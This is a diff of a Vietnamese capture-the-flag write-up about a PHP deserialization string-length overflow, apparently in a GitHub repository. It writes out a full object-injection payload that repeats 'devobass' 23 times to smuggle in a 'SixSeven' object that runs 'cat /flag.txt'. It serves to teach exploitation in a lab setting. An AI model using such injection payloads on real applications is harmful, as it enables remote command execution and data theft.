@@ -18,7 +18,9 @@ Mỗi khi `name` hoặc `wish` của class **Wish** chứa `devobass`, nó sẽ 
 <img width="716" height="547" alt="image" src="https://github.com/user-attachments/assets/5ed23732-07e8-41ed-8874-9e5324e56018" />
 
 Code chỉ thay thế chuỗi đã bị **serialize** những `devobass` có độ dài là 8, `idontlikethis` có độ dài là 13
+
 ⟹ Có thể khai thác bằng cách nhập `devobass` nhiều nhất sao cho có thể chèn class **SixSeven** vào phần bị tràn để chạy command
+
 Đọc file `Dockerfile` thấy flag nằm ở /flag.txt
 
 <img width="263" height="162" alt="image" src="https://github.com/user-attachments/assets/6d05ffd1-27c9-4ba6-b1be-49b747c67df2" />
@@ -52,9 +54,11 @@ echo serialize($x);
 ```
 
 **Chuỗi serialize:** O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}
+
 Ta cần tạo payload để nhập vào `name` với phần bị tràn là `";s:4:"wish";O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}} `
 
 Chuỗi này có độ dài là 115. Gọi x là số lần lặp lại chuỗi `devobass`. Để web có thể đọc hết phần bị tràn, ta có 8x + 115 ≤ 13x ⇔ x ≥ 23
+
 Vậy ta tạo payload: `[devobassx23]";s:4:"wish";O:8:"SixSeven":1:{s:4:"data";a:2:{s:6:"params";s:9:"loveiswar";s:7:"command";s:13:"cat /flag.txt";}}} `
 
 <img width="736" height="552" alt="image" src="https://github.com/user-attachments/assets/07612e43-c7b3-46ec-a00b-f4bb1aa796d3" />
